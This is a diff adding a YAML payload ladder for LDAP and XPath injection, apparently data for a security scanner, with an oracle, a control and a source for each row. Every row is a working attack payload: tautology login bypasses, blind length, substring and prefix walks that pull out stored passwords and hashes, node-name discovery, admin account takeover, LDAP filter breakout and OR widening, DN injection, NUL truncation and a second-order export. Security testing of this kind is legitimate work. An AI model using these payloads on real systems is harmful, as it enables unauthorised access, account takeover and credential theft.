@@ -1,0 +1,136 @@
+# LDAP filter and XPath predicate ladder: cheapest first, boolean before blind,
+# blind before second-order. Both grammars are small enough that the ladder can be
+# ordered by grammar fact rather than by payload folklore.
+table: payloads/ldap_ladders
+class: ldap_xpath_injection
+kind: ladder
+checked: "2026-11-27"
+note: >-
+  The ladder looks inverted for XPath: the "cheapest" rung is a lone apostrophe,
+  because XPath 1.0 has no in-literal escape sequence, so a quote is a parser
+  error and the error is the cheapest possible sink confirmation. For LDAP the
+  cheapest rung is the unescaped wildcard. Do not start either ladder with the
+  auth-bypass payload: on XPath a bypass needs the trailing quote to balance,
+  and on LDAP the bypass needs a filter template you have not yet proved exists.
+source: "docs/research/injection.md section 3 (compiled 2026-11-27); rfc-editor.org/rfc/rfc4515.txt; rfc-editor.org/rfc/rfc4514; w3.org/TR/1999/REC-xpath-19991116; cheatsheetseries.owasp.org LDAP Injection Prevention"
+rows:
+  - id: xpath-quote-error
+    when: "grammar == xpath"
+    do: "username=x'&password=x"
+    oracle: "500 whose body carries 'Could not parse XPath expression', 'XPathException', or an XPath parser position; the benign username=x name returns 200 with a normal page"
+    control: "username=x%27 returns the same error, proving the quote reached the parser and the failure is not a transport filter; a bound-variable implementation returns 200 with zero results for both"
+    proves: "the value is pasted into an XPath literal, with no escaping: the cheapest sink confirmation on this grammar"
+    source: "https://www.w3.org/TR/1999/REC-xpath-19991116/#NT-Literal (read 2026-11-27)"
+    checked: "2026-11-27"
+  - id: xpath-tautology
+    when: "grammar == xpath"
+    do: "username=' or '1'='1&password=' or '1'='1"
+    oracle: "login succeeds / the first user node is returned; the '1'='2 twin returns none, so the pair is a boolean differential"
+    control: "the '1'='2 twin on the same endpoint returns none while the '1'='1' twin returns a node - the two together are the proof, and a parametrised sink returns none for both"
+    proves: "predicate injection at the credential node; note the payload is quote-balanced because XPath has no comment syntax to swallow the template's trailing quote"
+    source: "https://www.w3.org/TR/1999/REC-xpath-19991116/#NT-Literal; https://portswigger.net/web-security/sql-injection (boolean differential shape, adapted)"
+    checked: "2026-11-27"
+  - id: xpath-structure-probe
+    when: "grammar == xpath"
+    do: "username=' or count(/*)>=1 or 'x'='x  then  count(/*)<0"
+    oracle: "true then false; a changed page/render between the two proves document evaluation without needing a credential match"
+    control: "count(/*)>=1 and count(/*)<0 cannot both be true of any document, so a true/false split across the pair is unambiguous evaluation"
+    proves: "document structure is reachable and count() is available, so extraction can walk node positions rather than guess names"
+    source: "https://www.w3.org/TR/1999/REC-xpath-19991116/ (count in the core function library, read 2026-11-27)"
+    checked: "2026-11-27"
+  - id: xpath-blind-length
+    when: "grammar == xpath and boolean_available == true"
+    do: "username=' or string-length(//user[1]/password)>5 or 'x'='x  then  >9999"
+    oracle: "true then false fixes a length bracket; binary-search the bracket with string-length(...)>=n to find the exact length"
+    control: "the >0 and >9999 pair returns true then false on the same endpoint, proving the length oracle is monotone before any character is guessed - a non-monotone oracle means the predicate is not being evaluated"
+    proves: "blind length discovery; the precondition for per-character extraction and the point at which the class becomes a data breach rather than a login bypass"
+    source: "https://www.w3.org/TR/1999/REC-xpath-19991116/ (string-length and substring, read 2026-11-27); extraction shape INFERRED from the standard blind technique"
+    checked: "2026-11-27"
+  - id: xpath-blind-substring
+    when: "grammar == xpath and length_known == true"
+    do: "username=' or substring(//user[1]/password,1,1)='a' or 'x'='x  walking the alphabet per position"
+    oracle: "exactly one character per position returns the true page; the walk ends when position > length, so the recovered string is complete and self-consistent"
+    control: "the same position with a character known to be absent (e.g. a control byte) returns false, so a true at another position is a real match and not an always-true predicate"
+    proves: "per-character extraction with core XPath 1.0 functions only - no extensions, no error text, no timing"
+    source: "https://www.w3.org/TR/1999/REC-xpath-19991116/ (substring, read 2026-11-27)"
+    checked: "2026-11-27"
+  - id: xpath-node-walk
+    when: "grammar == xpath and names_unknown == true"
+    do: "username=' or name(//*[1])='users' or 'x'='x  incrementing the node index"
+    oracle: "a true at index n names that node; walking n from 1 to count(/*) reveals the element names without prior knowledge of the document"
+    control: "name(//*[1]) compared against an invented name must be false for at least one index, proving the comparison reflects the document and not the predicate wrapper"
+    proves: "document discovery for blind extraction when no error text or sample XML is available; name() is a core function so no engine extension is needed"
+    source: "https://www.w3.org/TR/1999/REC-xpath-19991116/ (name in the core function library, read 2026-11-27)"
+    checked: "2026-11-27"
+  - id: xpath-users-nodeset
+    when: "grammar == xpath and auth_bypass_confirmed == true"
+    do: "username=' or //user[1]/username/text()='admin' or 'x'='x&password=anything"
+    oracle: "login succeeds as admin with an arbitrary password: the predicate selects the admin node regardless of the password clause"
+    control: "the same payload with //user[1]/username/text()='nosuchuser' returns none, so the success is the node selection and not a bypassed password check"
+    proves: "account takeover on top of the boolean oracle; distinct from the 1=1 tautology because it names the principal"
+    source: "https://www.w3.org/TR/1999/REC-xpath-19991116/ (read 2026-11-27); payload shape INFERRED from the credential-predicate template in docs/research/injection.md 3.2.1"
+    checked: "2026-11-27"
+  - id: ldap-wildcard-shortcut
+    when: "grammar == ldap"
+    do: "username=*&password=*"
+    oracle: "the first directory entry is returned or a session is minted; a correctly escaped sink treats * as a literal and returns zero entries"
+    control: "username=%2A returns zero on an escaping sink, so the raw-versus-encoded asterisk pair separates wildcard interpretation from literal matching"
+    proves: "the assertion value is not escaped; the LDAP analogue of the XPath lone quote, and the cheapest confirmation"
+    source: "https://www.rfc-editor.org/rfc/rfc4515.txt section 3 (present = attr EQUALS ASTERISK, read 2026-11-27)"
+    checked: "2026-11-27"
+  - id: ldap-filter-break-bind
+    when: "grammar == ldap and sink == auth_bind"
+    do: "username=admin)(&(uid=*&password=x"
+    oracle: "a bind or lookup succeeds as the first matching entry rather than 401; the injected )(& closes the app's assertion and opens a new AND-ed clause"
+    control: "username=admin%29%28%26%28uid%3D* with the metacharacters percent-encoded returns 401 like a nonexistent user, proving the raw form's success came from the parens"
+    proves: "filter-template breakout at the credential sink, with no wildcard in the payload - the shape that survives a filter that quotes its input but does not escape parens"
+    source: "https://www.rfc-editor.org/rfc/rfc4515.txt section 3 (filtercomp = and / or / not / item); https://cheatsheetseries.owasp.org/cheatsheets/LDAP_Injection_Prevention_Cheat_Sheet.html"
+    checked: "2026-11-27"
+  - id: ldap-or-widen
+    when: "grammar == ldap and sink == search"
+    do: "cn=x)(|(cn=*"
+    oracle: "the search returns every entry rather than the one matching cn=x; the result-set size is the oracle, no error needed"
+    control: "cn=x)(%7C(cn=*) with the pipe encoded returns the single-entry or zero-entry result, so the widening is attributable to the unescaped OR operator"
+    proves: "OR injection into a search filter: data exposure across the directory subtree, not just an auth bypass"
+    source: "https://www.rfc-editor.org/rfc/rfc4515.txt section 3; shape INFERRED from the (|(uid=*)(cn=*)) example in docs/research/injection.md 3.1.4"
+    checked: "2026-11-27"
+  - id: ldap-not-flip
+    when: "grammar == ldap and boolean_available == true"
+    do: "cn=x)(!(uid=x"
+    oracle: "the result set flips from one entry to none (or all to none), a 200 with a changed set and no error - a boolean oracle that needs no reflection"
+    control: "the escaped twin cn=x%29%28%21%28uid=x returns the unchanged single-entry result, proving the flip was the injected ! operator"
+    proves: "NOT injection as a stable boolean oracle, which is what blind attribute extraction is built on"
+    source: "https://www.rfc-editor.org/rfc/rfc4515.txt section 3 (filtercomp = ... / not / ...); payload shape INFERRED"
+    checked: "2026-11-27"
+  - id: ldap-blind-attribute
+    when: "grammar == ldap and boolean_available == true"
+    do: "username=*)(userPassword=a*  then  userPassword=z*, walking the prefix"
+    oracle: "one prefix per position returns >=1 entry, the others zero; the differential is the whole oracle and no error or reflection is required"
+    control: "the (*)(userPassword=*) form returns every entry and (*)(userPassword=nosuchprefix*) returns none, bracketing the oracle before the walk begins"
+    proves: "blind per-character extraction of a directory attribute, including a password hash - the LDAP analogue of the XPath substring walk"
+    source: "https://www.rfc-editor.org/rfc/rfc4515.txt section 3 (substring = attr EQUALS [initial] any [final]); extraction shape INFERRED, confirm the filter template"
+    checked: "2026-11-27"
+  - id: ldap-dn-traversal
+    when: "grammar == ldap and sink == dn_lookup"
+    do: "cn=admin,ou=users,dc=corp  ->  cn=admin,ou=users,dc=corp,dc=evil"
+    oracle: "the bind resolves against an entry in another naming context, or the response names a different object than the requested DN"
+    control: "the comma-escaped form cn=admin\\,ou=users fails with noSuchObject on the same server, so the successful resolution is DN concatenation and not a directory alias"
+    proves: "DN injection, which needs RFC 4514 escaping (\\ # + < > , ; \" =), not the RFC 4515 filter set - the two contexts have different specials"
+    source: "https://cheatsheetseries.owasp.org/cheatsheets/LDAP_Injection_Prevention_Cheat_Sheet.html (Distinguished Name Escaping section, read 2026-11-27)"
+    checked: "2026-11-27"
+  - id: ldap-null-truncation
+    when: "grammar == ldap"
+    do: "username=admin%00&password=x"
+    oracle: "a bind as admin succeeds with an arbitrary password, or the server errors with resultCode 34 (invalidDNSyntax) - either outcome proves the NUL was not escaped to \\00"
+    control: "username=admin returns 401 with the wrong password on the same endpoint, so a 200 on the NUL variant is the truncation and not a cached session"
+    proves: "NUL truncation, the LDAP form of a string-terminator bug; RFC 4515 lists NUL among the five octets that MUST be escaped"
+    source: "https://www.rfc-editor.org/rfc/rfc4515.txt section 3 - NUL (0x00) is represented as \\00"
+    checked: "2026-11-27"
+  - id: ldap-second-order-export
+    when: "grammar == ldap and second_order_available == true"
+    do: "store cn=MetisCanary*)(uid=* in a profile field, then trigger the directory-sync or report job and read the exported row"
+    oracle: "the export contains every entry the filter matched, not just the marker, or the job fails with a filter error naming the generated filter"
+    control: "the benign run with cn=MetisCanary stores and exports the literal marker and one row, so a widened export is the second-order read path executing the stored filter"
+    proves: "second-order LDAP injection: the write is escaped and the sync/report reader concatenates, which is invisible if only the write path is tested"
+    source: "docs/research/injection.md rows 1.5.1-1.5.3 (second-order and async read paths, compiled 2026-11-27); LDAP variant INFERRED"
+    checked: "2026-11-27"
